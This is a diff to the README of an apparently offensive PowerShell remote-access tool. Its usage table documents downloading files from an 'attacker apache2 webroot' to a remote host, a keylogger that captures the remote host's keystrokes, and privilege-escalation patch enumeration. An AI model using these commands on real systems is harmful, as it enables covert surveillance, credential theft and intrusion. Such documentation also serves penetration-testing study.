@@ -106,7 +106,7 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 |-SKill  |Kill python (@webserver) remote proccess(s) in **'xx'** seconds<br />This parameter can not be used together with other parameters<br />**Kill the webserver in 2 seconds:** .\webserver.ps1 -SKill 2|int|0|
 |-Download|Downloads File from attacker apache2 webroot to @webserver remote<br />working directory (Remark: 'Double quotes are mandatory in value inputs')<br />This parameter can not be used together with other parameters<br />**Syntax:** .\webserver.ps1 -Download "\<apache2-IP\>,\<FileName.ps1\>"<br />**Download File:** .\webserver.ps1 -Download "192.168.1.73,Client.ps1"|string|False|
 |-Keylogger|Capture remote host keystrokes ($Env:TMP\void.exe\|void.log)<br />**Capture remote host keystrokes:** .\webserver.ps1 -Keylogger Start<br />**Stop keylogger process and delete files:** .\webserver.ps1 -Keylogger Stop|string|False|
-|-EOP|Find missing software patchs for privilege escalation<br />This parameter can not be used together with other parameters<br />**Find missing software patchs:** .\webserver.ps1 -EOP CVE<br/>**Find Missing software Patchs and list KB:** .\webserver.ps1 -EOP ALL|string|False|
+|-EOP|Find missing software patchs for privilege escalation<br />This parameter can not be used together with other parameters<br />**Find missing software patchs:** .\webserver.ps1 -EOP CVE<br/>**Find Missing software Patchs and list KB:** .\webserver.ps1 -EOP ALL<br />**Find missing KB patchs:** .\webserver.ps1 -EOP HOTFIXS|string|False|
 
 ![rasta-mouse-EOP](https://user-images.githubusercontent.com/23490060/102644892-7f62ac80-4159-11eb-8ad2-83eb7a3318af.png)<br />
 
